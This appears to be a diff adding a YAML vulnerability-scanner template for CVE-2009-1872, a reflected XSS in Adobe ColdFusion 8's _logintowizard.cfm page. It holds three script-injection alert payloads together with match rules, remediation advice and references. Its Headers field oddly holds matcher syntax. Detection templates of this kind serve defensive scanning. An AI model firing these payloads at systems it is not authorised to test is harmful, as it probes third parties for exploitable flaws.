@@ -1,0 +1,75 @@
+Id:
+VulnIde: 'vuln-Tss-20948'
+Name: 'Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldfusion 8 linked XSS vulnerabili'
+CVEId: 'CVE-2009-1872'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/CFIDE/wizards/common/_logintowizard.cfm?q=$payload'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    Payloads:
+      - '"><script>alert(tss918722)</script>'
+      - '"><script>alert(tss918723)</script>'
+      - '"><script>alert(tss091872)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（3 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tss918722
+      tss918723
+      tss091872
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /CFIDE/wizards/common/_logintowizard.cfm，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-cve-2009-1872-2.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+  - vuln-cve-2009-1872-3.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+  - vuln-cve-2009-1872.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://nvd.nist.gov/vuln/detail/CVE-2009-1872 https://www.securityfocus.com/archive/1/505803/100/0/threaded
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldfusion 8 linked XSS vulnerabili
+    Description: |
+      【合并说明】本模板由 3 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /CFIDE/wizards/common/_logintowizard.cfm，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-cve-2009-1872-2.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+      - vuln-cve-2009-1872-3.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+      - vuln-cve-2009-1872.yaml | Adobe Coldfusion 8链接XSS配件CVE-2009-1872_Adobe Coldf
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x3)
+    Description: |
+      Merged from 3 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
